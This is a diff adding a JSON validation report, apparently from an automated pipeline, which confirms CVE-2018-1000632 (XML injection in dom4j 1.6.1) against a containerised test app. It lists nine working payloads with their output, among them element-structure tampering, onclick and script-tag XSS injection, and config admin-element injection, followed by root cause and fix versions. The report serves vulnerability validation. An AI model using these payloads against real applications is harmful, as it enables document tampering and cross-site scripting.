@@ -1,0 +1,113 @@
+{
+  "validation_id": "c8748cf3-ed55-4ea8-864d-3a40938c7c99_validation",
+  "blueprint_id": "c8748cf3-ed55-4ea8-864d-3a40938c7c99",
+  "cve_id": "CVE-2018-1000632",
+  "ghsa_id": "GHSA-6pcc-3rfx-4gpm",
+  "package": "dom4j:dom4j",
+  "version": "1.6.1",
+  "validation_result": "EXPLOITABLE",
+  "score": 0.95,
+  "confidence": "HIGH",
+  "timestamp": "2026-02-07T10:00:00Z",
+  "exploit_script": "CVE-2018-1000632_exploit.py",
+  "exit_code": 0,
+  "test_results": {
+    "total_tests": 9,
+    "successful": 9,
+    "success_rate": "100%",
+    "tests": [
+      {
+        "name": "element_angle_brackets",
+        "result": "PASS",
+        "description": "Angle brackets in element name created additional XML elements - document structure tampered",
+        "payload": "injected><evil attr=\"malicious\"/><x",
+        "evidence": "<root><injected><evil attr=\"malicious\"/><x>normal-value</injected>"
+      },
+      {
+        "name": "element_ampersand",
+        "result": "PASS",
+        "description": "Ampersand in element name accepted without validation",
+        "payload": "test&injected",
+        "evidence": "<root><test&injected>value</test&injected></root>"
+      },
+      {
+        "name": "attr_quote_injection",
+        "result": "PASS",
+        "description": "Double quote injection in attribute name created additional attributes - XSS-via-XML confirmed",
+        "payload": "x\" onclick=\"alert(1)\" y=\"z",
+        "evidence": "<item x\" onclick=\"alert(1)\" y=\"z=\"injected\"/>"
+      },
+      {
+        "name": "colon_prefix",
+        "result": "PASS",
+        "description": "Element name starting with colon accepted - namespace confusion possible",
+        "payload": ":evil:element",
+        "evidence": "<:evil:element>injected</:evil:element>"
+      },
+      {
+        "name": "exclamation_mark",
+        "result": "PASS",
+        "description": "Exclamation mark in element name accepted - comment/CDATA injection possible",
+        "payload": "!--injected-comment--",
+        "evidence": "<!--injected-comment-->hidden</!--injected-comment-->"
+      },
+      {
+        "name": "config_injection",
+        "result": "PASS",
+        "description": "Realistic config injection - injected <admin> element into configuration XML",
+        "payload": "debug/><admin enabled=\"true\"/><x",
+        "evidence": "<debug/><admin enabled=\"true\"/><x type=\"string\">true</debug/>"
+      },
+      {
+        "name": "namespace_xss_prefix",
+        "result": "PASS",
+        "description": "XSS payload accepted as namespace prefix via Namespace.<init> constructor - no validation",
+        "payload": "<script>alert(1)</script>",
+        "evidence": "<<script>alert(1)</script>:data xmlns:<script>alert(1)</script>=\"http://example.com/evil\">injected"
+      },
+      {
+        "name": "namespace_ampersand",
+        "result": "PASS",
+        "description": "Ampersand in namespace prefix accepted via Namespace.<init> - no NCName validation",
+        "payload": "foo&bar",
+        "evidence": "<foo&bar:item xmlns:foo&bar=\"http://example.com/ns\">test</foo&bar:item>"
+      },
+      {
+        "name": "namespace_factory",
+        "result": "PASS",
+        "description": "DocumentHelper.createNamespace() factory method also accepts invalid prefix - routes to Namespace.<init>",
+        "payload": "a\"><evil xmlns:a=\"x",
+        "evidence": "<root xmlns:a\"><evil xmlns:a=\"x=\"http://evil.com\"><a\"><evil xmlns:a=\"x:data>injected"
+      }
+    ]
+  },
+  "vulnerable_functions_coverage": {
+    "org.dom4j.QName.<init>": {
+      "covered": true,
+      "evidence": "Tests 3-8 exercise QName constructor via Element.addElement() and Element.addAttribute(). All invalid characters accepted without validation.",
+      "call_chain": "VulnerableController -> root.addElement(elementName) -> DefaultElement.addElement(name) -> QName(name) constructor",
+      "tests": ["element_angle_brackets", "element_ampersand", "attr_quote_injection", "colon_prefix", "exclamation_mark", "config_injection"]
+    },
+    "org.dom4j.Namespace.<init>": {
+      "covered": true,
+      "evidence": "Tests 9-11 exercise Namespace constructor directly and via factory. XSS payloads, ampersand, and quote injection all accepted as namespace prefix without NCName validation.",
+      "call_chain": "VulnerableController -> new Namespace(nsPrefix, nsUri) -> Namespace constructor (no validation in 1.6.1)",
+      "tests": ["namespace_xss_prefix", "namespace_ampersand", "namespace_factory"]
+    }
+  },
+  "vulnerability_analysis": {
+    "type": "XML Injection",
+    "cwe": "CWE-91",
+    "root_cause": "dom4j 1.6.1 QName constructor and Namespace constructor accept ANY string without validation. No regex checks against XML specification (NameStartChar, NameChar, NCName, QName).",
+    "impact": "Attacker who controls input to addElement(), addAttribute(), or Namespace constructor can inject XML special characters to tamper with XML document structure. This can lead to: (1) XML structure tampering, (2) XSS via injected attributes like onclick, (3) Configuration manipulation, (4) Downstream parser confusion, (5) Namespace confusion via injected prefixes.",
+    "fix": "Fixed in org.dom4j:dom4j 2.0.3 and 2.1.1 by adding regex-based XML name validation per W3C XML 1.0 specification to both QName and Namespace constructors.",
+    "exploitability": "HIGH - any application using dom4j to create XML from user input is vulnerable"
+  },
+  "container_info": {
+    "container_name": "vulnapp-cve-2018-1000632",
+    "port": 8285,
+    "image": "vulnapp-cve-2018-1000632:latest",
+    "framework": "spring-boot-2.3.9",
+    "java_version": "11"
+  }
+}
